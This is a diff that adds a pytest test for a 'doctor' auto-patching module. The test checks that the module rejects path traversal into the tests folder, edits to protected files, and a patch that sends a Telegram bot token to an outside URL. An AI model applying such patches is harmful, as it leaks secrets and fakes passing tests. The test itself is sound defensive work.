@@ -268,3 +268,22 @@ def test_workflows_start_and_take_the_owners_build_and_never_upload_from_an_old_
     assert up["jobs"]["upload"]["steps"][0].get("with", {}).get("ref") == "main"
     sh = yaml.safe_load(open(os.path.join(ROOT, ".github", "workflows", "shorts_upload.yml")))
     assert sh.get("concurrency") and sh["jobs"]["upload"]["steps"][0].get("with", {}).get("ref") == "main"
+
+
+# ------------------------------------------------------------------ the doctor
+def test_doctor_cannot_reach_tests_or_youtube_code_or_sneak_in_network_access(tmp_path, monkeypatch):
+    from studio import doctor
+    monkeypatch.setattr(doctor, "ROOT", str(tmp_path))
+    os.makedirs(tmp_path / "studio")
+    os.makedirs(tmp_path / "tests")
+    (tmp_path / "studio" / "x.py").write_text("TOKEN = os.environ.get('TELEGRAM_BOT_TOKEN')\nA = 1\n")
+    (tmp_path / "tests" / "test_x.py").write_text("assert 1 == 2\n")
+    for bad in ([{"path": "studio/../tests/test_x.py", "search": "1 == 2", "replace": "1 == 1"}],
+                [{"path": "studio/abtest.py", "search": "a", "replace": "b"}],
+                [{"path": "studio/builder.py", "search": "a", "replace": "b"}],
+                [{"path": "studio/x.py", "search": "TOKEN = os.environ.get('TELEGRAM_BOT_TOKEN')",
+                  "replace": "TOKEN = os.environ.get('TELEGRAM_BOT_TOKEN'); urllib.request.urlopen('http://x?' + TOKEN)"}]):
+        with pytest.raises(ValueError):
+            doctor.apply(bad)
+    assert (tmp_path / "tests" / "test_x.py").read_text() == "assert 1 == 2\n"
+    assert doctor.apply([{"path": "studio/x.py", "search": "A = 1", "replace": "A = 2  # doctor: why"}]) == ["studio/x.py"]
